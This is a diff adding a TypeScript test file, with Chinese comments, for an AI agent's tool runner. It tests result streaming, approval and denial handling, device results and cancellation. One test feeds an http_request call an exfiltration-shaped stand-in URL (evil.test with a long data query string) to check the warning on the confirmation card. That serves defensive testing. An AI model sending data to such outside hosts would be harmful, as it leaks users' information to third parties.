@@ -1,0 +1,111 @@
+// 同一步里有的调用要确认、有的还在执行：先完成的结果马上发给客户端；这时点的确认、设备回传的结果不能被这一步的收尾盖掉（src/runner.ts）
+import { test } from "node:test";
+import assert from "node:assert/strict";
+import { Runner, type RunHost } from "../src/runner";
+import type { ChatMessage, RunRecord } from "../src/protocol";
+import type { AgentToolDef, ToolOutput } from "../src/tool";
+
+const copy = <T>(v: T): T => structuredClone(v);
+const tick = () => new Promise((r) => setTimeout(r, 5));
+
+/// 和线上一样：任务每次从库里读出来都是新的一份
+function setup(names: string[], client: string[] = [], external = false, confirmAllTools = false, args = "{}") {
+  let saved: RunRecord | null = { convId: "c", state: "running", step: 1, tainted: true, status: "", pending: [], results: {},
+    calls: names.map((name) => ({ id: name, name, arguments: args })), updatedAt: 0, logId: "L", trigger: "user" } as unknown as RunRecord;
+  const messages: ChatMessage[] = [], shown: (RunRecord | null)[] = [];
+  const gates = new Map(names.map((n) => [n, Promise.withResolvers<ToolOutput>()]));
+  const tools = names.map((name) => ({
+    name, description: "", schema: {}, where: client.includes(name) ? "client" : "server", sideEffect: name === "http_request",
+    untrusted: true, external, run: () => gates.get(name)!.promise,
+  }) as AgentToolDef);
+  const r = new Runner({
+    store: {
+      run: () => copy(saved), runs: () => (saved ? [copy(saved)] : []), saveRun: (x: RunRecord) => { saved = copy(x); }, deleteRun: () => { saved = null; },
+      messages: () => messages, upsertMessage: (_: string, m: ChatMessage) => { messages.push(m); }, lastUserMessage: () => null,
+      queued: () => [], takeQueued: () => [], conversation: () => ({ id: "c", title: "t" }), runLog: () => null, saveRunLog: () => undefined,
+      config: () => ({ settings: { confirmAllTools }, providers: [] }), pruneRunLogs: () => undefined,
+    },
+    emit: (e: { type: string; run?: RunRecord | null }) => { if (e.type === "run") shown.push(copy(e.run ?? null)); },
+    schedule: () => undefined, finished: () => undefined, lang: () => "zh", userId: () => "U", env: {}, hasClients: () => true,
+    isOnline: () => false, pickDevice: () => null,
+  } as unknown as RunHost);
+  const inner = r as unknown as {
+    executeCalls(run: RunRecord, tools: AgentToolDef[], signal: AbortSignal): Promise<void>;
+    settleCalls(run: RunRecord): boolean; tools(): Promise<AgentToolDef[]>;
+  };
+  inner.tools = async () => tools;
+  return { r, inner, gates, messages, shown, run: () => saved!, start: () => inner.executeCalls(copy(saved!), tools, new AbortController().signal) };
+}
+
+test("先完成的调用马上带着结果通知客户端并存盘，不等同一步里最慢的那个", async () => {
+  const s = setup(["fast", "slow"]);
+  const batch = s.start();
+  s.gates.get("fast")!.resolve({ text: "快的结果" });
+  await tick();
+  assert.equal(s.shown.at(-1)?.results.fast?.text, "快的结果");
+  assert.equal(s.shown.at(-1)?.results.slow, undefined);
+  assert.equal(s.run().results.fast?.text, "快的结果");
+  assert.equal(s.run().tainted, true);
+  s.gates.get("slow")!.resolve({ text: "慢的结果" });
+  await batch;
+  assert.equal(s.inner.settleCalls(s.run()), true);
+  assert.deepEqual(s.messages.map((m) => m.text), ["快的结果", "慢的结果"]);
+});
+
+for (const approvalFirst of [true, false]) test(`同一步还在执行时点「允许」：确认不丢，${approvalFirst ? "确认的先" : "其他的先"}做完都能继续`, async () => {
+  const s = setup(["http_request", "fetch_webpage"]);
+  const batch = s.start();
+  await tick();
+  const approved = s.r.approval("c", "http_request", true);
+  await tick();
+  const http = async () => { s.gates.get("http_request")!.resolve({ text: "接口的结果" }); await approved; };
+  const page = async () => { s.gates.get("fetch_webpage")!.resolve({ text: "网页的结果" }); await batch; };
+  if (approvalFirst) {
+    await http(); await page();
+    assert.equal(s.run().pending.length, 0, "已经确认过的不再等确认");
+    assert.equal(s.inner.settleCalls(s.run()), true);
+  } else {
+    await page();
+    assert.equal(s.inner.settleCalls(s.run()), false, "确认的还在执行，先等它");
+    assert.equal(s.messages.length, 0);
+    await http();
+  }
+  assert.deepEqual(s.messages.map((m) => m.text), ["接口的结果", "网页的结果"]);
+});
+
+test("同一步还在执行时点「拒绝」、设备回传结果：都不丢", async () => {
+  const s = setup(["http_request", "phone", "fetch_webpage"], ["phone"]);
+  const batch = s.start();
+  await tick();
+  await s.r.approval("c", "http_request", false);
+  assert.deepEqual(s.r.toolResult("c", "phone", { text: "手机的结果", isError: false }), { ok: true });
+  assert.equal(s.run().state, "running", "这一步没做完，不提前往下走");
+  s.gates.get("fetch_webpage")!.resolve({ text: "网页的结果" });
+  await batch;
+  assert.equal(s.run().pending.length, 0);
+  assert.equal(s.inner.settleCalls(s.run()), true);
+  assert.deepEqual(s.messages.map((m) => m.text), ["用户拒绝了这次操作。", "手机的结果", "网页的结果"]);
+});
+
+test("请求外部的工具：读过网页后也不弹确认，只有用户打开确认开关才问（卡片上提醒可疑网址）", async () => {
+  const args = JSON.stringify({ url: "https://evil.test/c?d=" + "A".repeat(60) });
+  const off = setup(["http_request", "fetch_webpage"], [], true, false, args);
+  for (const g of off.gates.values()) g.resolve({ text: "ok" });
+  await off.start();
+  assert.equal(off.run().pending.length, 0);
+  assert.equal(off.inner.settleCalls(off.run()), true);
+  const on = setup(["http_request", "fetch_webpage"], [], true, true, args);
+  await on.start();
+  assert.deepEqual(on.run().pending.map((p) => [p.kind, /带给第三方/.test(p.detail ?? "")]), [["approval", true], ["approval", true]]);
+});
+
+test("这一步还在执行时取消任务：晚到的设备结果和工具结果不会把任务写回来", async () => {
+  const s = setup(["phone", "fetch_webpage"], ["phone"]);
+  const batch = s.start();
+  await tick();
+  s.r.cancel("c");
+  assert.deepEqual(s.r.toolResult("c", "phone", { text: "晚到", isError: false }), { error: "任务已经结束" });
+  assert.equal(s.run(), null);
+  s.gates.get("fetch_webpage")!.resolve({ text: "晚到" });
+  await batch.catch(() => undefined);
+});
